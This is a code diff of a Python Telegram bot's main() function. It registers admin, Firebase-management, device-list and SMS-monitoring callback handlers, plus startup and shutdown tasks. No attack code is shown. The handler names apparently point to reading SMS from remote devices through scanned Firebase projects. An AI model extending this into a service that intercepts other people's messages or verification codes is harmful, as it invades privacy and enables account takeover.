-    app.add_handler(MessageHandler(filters.PHOTO, photo_handler))
-    app.add_handler(MessageHandler(filters.VIDEO, video_broadcast_handler))
-    app.add_handler(MessageHandler(filters.Document.ALL, doc_broadcast_handler))
-    app.add_handler(MessageHandler(filters.Sticker.ALL, sticker_broadcast_handler))
-    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, text_handler))
-    app.add_error_handler(error_handler)
-    app.job_queue.run_repeating(auto_fetch, interval=AUTO_REFRESH, first=3, name="auto_fetch")
+    app.add_handler(CommandHandler("start", start_cmd))
+    app.add_handler(CommandHandler("admin", admin_cmd))
+    app.add_handler(CallbackQueryHandler(
+        admin_callback,
+        pattern=r"^admin_(back|stats|channels|add_channel|add_firebase|manage_fb|broadcast|toggle_maintenance|toggle_captcha|remove_channel:\d+|fb_refresh:\d+|fb_delete:\d+|fb_info:\d+|gift_access|gift_single|gift_all)$"))
+    app.add_handler(CallbackQueryHandler(generate_number_callback,
+                                          pattern="^generate_number$"))
+    app.add_handler(CallbackQueryHandler(
+        menu_callback,
+        pattern=r"^(device_list|menu_back|dev:.+|sms_refresh:.+|sms:.+|smsmon:.+|smsmon_stop:.+|force_verify|scan_active|scan_fb:\d+|delete_fb:\d+|fbnoop:\d+|noop|devpage:\d+|manage_firebase)$"))
+    app.add_handler(MessageHandler(
+        filters.TEXT & ~filters.COMMAND & filters.ChatType.PRIVATE,
+        text_router))
+    app.add_error_handler(_telegram_error_handler)
 
-    logger.info("✅ Bot running! Send /start on Telegram.")
+    async def _post_init(application):
+        global bot_instance, BOT_USERNAME
+        bot_instance = application.bot
+        try:
+            me = await application.bot.get_me()
+            BOT_USERNAME = me.username or "YourBot"
+            logger.info("Bot username cached: @%s", BOT_USERNAME)
+        except Exception as exc:
+            logger.warning("could not cache bot username: %s", exc)
+            BOT_USERNAME = "YourBot"
+        application.bot_data["maintenance_task"] = asyncio.create_task(
+            _maintenance_loop(application.bot))
+        application.bot_data["device_refresh_task"] = asyncio.create_task(
+            _global_device_refresh_loop())
+
+    async def _post_stop_with_cleanup(application):
+        task = application.bot_data.pop("maintenance_task", None)
+        if task and not task.done():
+            task.cancel()
+            await asyncio.gather(task, return_exceptions=True)
+        task = application.bot_data.pop("device_refresh_task", None)
+        if task and not task.done():
+            task.cancel()
+            await asyncio.gather(task, return_exceptions=True)
+        await _post_stop(application)
+
+    app.post_init = _post_init
+    app.post_shutdown = _post_stop_with_cleanup
+    print("Bot running...")
     app.run_polling(allowed_updates=Update.ALL_TYPES, drop_pending_updates=True)
+
 
 if __name__ == "__main__":
     main()
